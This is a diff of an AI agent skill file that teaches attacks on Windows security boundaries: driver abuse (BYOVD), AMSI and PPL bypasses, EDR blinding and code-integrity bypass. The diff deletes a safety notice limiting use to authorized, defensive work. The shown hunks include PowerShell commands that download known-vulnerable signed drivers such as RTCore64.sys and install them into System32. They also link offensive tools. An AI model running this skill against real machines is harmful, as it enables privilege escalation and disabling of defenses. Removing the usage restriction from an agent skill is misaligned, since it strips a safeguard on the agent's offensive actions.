@@ -1,17 +1,14 @@
 ---
 name: offensive-windows-boundaries
-description: "windows-boundaries security assessment checklist (authorized use only)."
+description: "Windows security boundary taxonomy and attack surface enumeration: kernel/user boundary, sandbox boundaries (LPAC, AppContainer), COM/RPC boundaries, hypervisor boundary, trust level transitions. Use when planning privilege escalation paths, sandbox escapes, or understanding Windows security architecture."
 ---
-
-> **Safety adaptation (local install):** Authorized, defensive use only — apply solely to systems the user owns or has explicit written permission to assess. Never exfiltrate secrets, bypass safeguards, or run destructive actions. Source: SnailSploit/claude-red (MIT License, Copyright (c) 2024-2025 SnailSploit / Kai Aizen).
-
 
 # SKILL: Week 7: Defeating Windows Security Boundaries
 
 ## Metadata
 - **Skill Name**: windows-boundaries
 - **Folder**: offensive-windows-boundaries
-- **Source**: SnailSploit/offensive-checklist/blob/main/7-windows-boundaries.md
+- **Source**: https://github.com/SnailSploit/offensive-checklist/blob/main/7-windows-boundaries.md
 
 ## Description
 Windows security boundary taxonomy and attack surface enumeration: kernel/user boundary, sandbox boundaries (LPAC, AppContainer), COM/RPC boundaries, hypervisor boundary, trust level transitions. Use when planning privilege escalation paths, sandbox escapes, or understanding Windows security architecture.
@@ -88,7 +85,7 @@ By the end of this week, you should have completed:
   - _Online Resources_:
     - [DEFCON 27 - Exploiting Windows Exploit Mitigation for ROP Exploits](https://www.youtube.com/watch?v=gIJOtP1AC3A)
     - [Sandbox Mitigations](https://troopers.de/media/filer_public/f6/07/f6076037-85e0-42b7-9a51-507986edafce/the_joy_of_sandbox_mitigations_export.pdf)
-    - Offensive Windows Internals
+    - [Offensive Windows Internals](https://github.com/matthieu-hackwitharts/Win32_Offensive_Cheatsheet)
   - _Tool Setup_:
     - Process Hacker / System Informer
     - WinDbg Preview with mitigation inspection scripts
@@ -358,7 +355,7 @@ void EnumerateDrivers() {
 
     printf("\n[*] Check against vulnerable driver list:\n");
     printf("    https://www.loldrivers.io/\n");
-    printf("    magicsword-io/LOLDrivers\n");
+    printf("    https://github.com/magicsword-io/LOLDrivers\n");
 }
 
 // XFG (eXtended Flow Guard) - finer-grained CFI than CFG
@@ -1772,7 +1769,7 @@ Based on your recon, document:
     - [Introduction to Sandbox Evasion and AMSI Bypasses](https://www.youtube.com/watch?v=F_BvtXzH4a4)
     - [Blind EDR with Windows Symbolic Link](https://www.zerosalarium.com/2025/01/byovd%20next%20level%20blind%20EDR%20windows%20symbolic%20link.html)
     - [S3cur3Th1sSh1t - AMSI Bypass Compilation](https://s3cur3th1ssh1t.github.io/Bypass_AMSI_by_manual_modification/)
-    - AMSITrigger Tool - Find AMSI trigger strings
+    - [AMSITrigger Tool](https://github.com/RythmStick/AMSITrigger) - Find AMSI trigger strings
 
 ### Context: Why AMSI Matters for Red Teams
 
@@ -4600,8 +4597,8 @@ int main(int argc, char* argv[]) {
     - [Bypassing Windows Administrator Protection](https://projectzero.google/2026/26/windows-administrator-protection.html)
   - _Online Resources_:
     - [ PPLdump Is Dead. Long Live PPLdump](https://www.youtube.com/watch?v=5xteW8Tm410)
-    - PPLdump Tool - Archived PPL bypass tool
-    - PPLKiller - Older Kernel-based bypass
+    - [PPLdump Tool](https://github.com/itm4n/PPLdump) - Archived PPL bypass tool
+    - [PPLKiller](https://github.com/RedCursorSecurityConsulting/PPLKiller) - Older Kernel-based bypass
   - _Tool Setup_:
     - Mimikatz (for credential extraction)
     - WinDbg (kernel debugging)
@@ -4655,16 +4652,16 @@ New-Item -ItemType Directory -Path "C:\Windows_Mitigations_Lab\drivers" -Force
 cd C:\Windows_Mitigations_Lab\drivers
 
 # Download K7RKScan.sys (K7 Computing - CVE-2025-52915)
-Invoke-WebRequest -Uri "magicsword-io/LOLDrivers/raw/main/drivers/b16e217cdca19e00c1b68bdfb28ead53b20adeabd6edcd91542f9fbf48942877.bin" -OutFile "K7RKScan.sys"
+Invoke-WebRequest -Uri "https://github.com/magicsword-io/LOLDrivers/raw/main/drivers/b16e217cdca19e00c1b68bdfb28ead53b20adeabd6edcd91542f9fbf48942877.bin" -OutFile "K7RKScan.sys"
 
 # Download ksapi64.sys (Kingsoft)
-Invoke-WebRequest -Uri "magicsword-io/LOLDrivers/raw/main/drivers/a7681a49d1ac6efb31409f17a7011a8b.bin" -OutFile "ksapi64.sys"
+Invoke-WebRequest -Uri "https://github.com/magicsword-io/LOLDrivers/raw/main/drivers/a7681a49d1ac6efb31409f17a7011a8b.bin" -OutFile "ksapi64.sys"
 
 # Download BdApiUtil64.sys (Baidu)
-Invoke-WebRequest -Uri "magicsword-io/LOLDrivers/raw/main/drivers/29e1264dd642b646fbef9bd347b1b860.bin" -OutFile "BdApiUtil64.sys"
+Invoke-WebRequest -Uri "https://github.com/magicsword-io/LOLDrivers/raw/main/drivers/29e1264dd642b646fbef9bd347b1b860.bin" -OutFile "BdApiUtil64.sys"
 
 # Download wamsdk.sys (WatchDog - newest, 2025)
-Invoke-WebRequest -Uri "magicsword-io/LOLDrivers/raw/main/drivers/b6b51508ad6f462c45fe102c85d246c8.bin" -OutFile "wamsdk.sys"
+Invoke-WebRequest -Uri "https://github.com/magicsword-io/LOLDrivers/raw/main/drivers/b6b51508ad6f462c45fe102c85d246c8.bin" -OutFile "wamsdk.sys"
 
 # Verify signatures
 Get-AuthenticodeSignature .\*.sys
@@ -4724,7 +4721,7 @@ sc.exe query BdApiUtil64
 
 ```bash
 # Download RTCore64.sys
-Invoke-WebRequest -Uri "Processus-Thief/PsNotifRoutineUnloader/raw/main/RTCore64.sys" -OutFile "C:\Windows_Mitigations_Lab\drivers\RTCore64.sys"
+Invoke-WebRequest -Uri "https://github.com/Processus-Thief/PsNotifRoutineUnloader/raw/main/RTCore64.sys" -OutFile "C:\Windows_Mitigations_Lab\drivers\RTCore64.sys"
 
 # Copy and load
 Copy-Item "C:\Windows_Mitigations_Lab\drivers\RTCore64.sys" -Destination "C:\Windows\System32\drivers\RTCore64.sys"
@@ -5392,7 +5389,7 @@ int wmain(int argc, wchar_t* argv[]) {
     if (GetFileAttributesW(driverPath) == INVALID_FILE_ATTRIBUTES) {
         printf("\n[-] Driver file not found: %ls\n", driverPath);
         printf("\n[*] Download from LOLDrivers:\n");
-        printf("    Invoke-WebRequest -Uri \"magicsword-io/LOLDrivers/raw/main/drivers/29e1264dd642b646fbef9bd347b1b860.bin\" -OutFile \"%ls\"\n", BDAPI_FILENAME);
+        printf("    Invoke-WebRequest -Uri \"https://github.com/magicsword-io/LOLDrivers/raw/main/drivers/29e1264dd642b646fbef9bd347b1b860.bin\" -OutFile \"%ls\"\n", BDAPI_FILENAME);
         return 1;
     }
     printf("[+] Driver file found\n");
@@ -8580,7 +8577,7 @@ if __name__ == "__main__":
     - [LOLBAS Project](https://lolbas-project.github.io/) - Living Off the Land Binaries and Scripts
   - _Online Resources_:
     - [SpecterOps - Subverting Trust in Windows](https://www.youtube.com/watch?v=wxmxxgL6Nz8) - CI policy bypass
-    - WDAC Bypass Catalog - Community-maintained bypass list
+    - [WDAC Bypass Catalog](https://github.com/bohops/UltimateWDACBypassList) - Community-maintained bypass list
     - [Red Teaming in the EDR Age](https://www.youtube.com/watch?v=l8nkXCOYQC4) - Practical signing
     - [Windows Internals - Code Integrity](https://www.microsoftpressstore.com/store/windows-internals-part-2-9780135462331)
   - _Tool Setup_:
@@ -12005,7 +12002,7 @@ BOOL DemonstratePhant0mTechnique() {
     printf("  - No service stop event generated (stealthier than stopping service)\n\n");
 
     printf("REFERENCE:\n");
-    printf("  Phant0m: hlldz/Phant0m\n");
+    printf("  Phant0m: https://github.com/hlldz/Phant0m\n");
     printf("  Full implementation with thread start address checking\n");
 
     return TRUE;
@@ -12914,12 +12911,12 @@ int main(int argc, char* argv[]) {
     printf("\n==========================================================\n");
     printf("NEXT STEPS:\n");
     printf("  1. Load HEVD for safe exploitation practice:\n");
-    printf("     hacksysteam/HackSysExtremeVulnerableDriver\n");
+    printf("     https://github.com/hacksysteam/HackSysExtremeVulnerableDriver\n");
     printf("  2. Use WinDbg to trace IOCTL handling:\n");
     printf("     bp <DriverName>!DeviceIoControlHandler\n");
     printf("     dt nt!_IRP @rcx; dt nt!_IO_STACK_LOCATION poi(@rcx+0xb8)\n");
     printf("  3. Check LOLDrivers for BYOVD candidates:\n");
-    printf("     magicsword-io/LOLDrivers\n");
+    printf("     https://github.com/magicsword-io/LOLDrivers\n");
     printf("==========================================================\n");
 
     return 0;
